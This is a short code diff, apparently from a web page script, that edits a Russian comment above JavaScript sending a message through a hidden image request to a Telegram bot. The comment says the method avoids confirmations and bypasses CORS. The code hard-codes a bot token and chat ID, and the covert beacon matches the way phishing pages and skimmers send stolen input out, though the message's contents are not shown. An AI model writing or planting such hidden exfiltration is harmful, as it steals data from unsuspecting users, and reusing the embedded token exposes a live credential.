@@ -36,7 +36,7 @@
             const token = "8875265015:AAEp_aEK3gmYBMoX0UcR9NzgYrJuA_vzMdM";
             const chat_id = "7035963814";
 
-            // Отправляем через скрытое изображение (не вызывает подтверждений и работает везде)
+            // Отправляем через скрытое изображение (обходит CORS)
             var img = new Image();
             img.src = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(msg)}`;
 
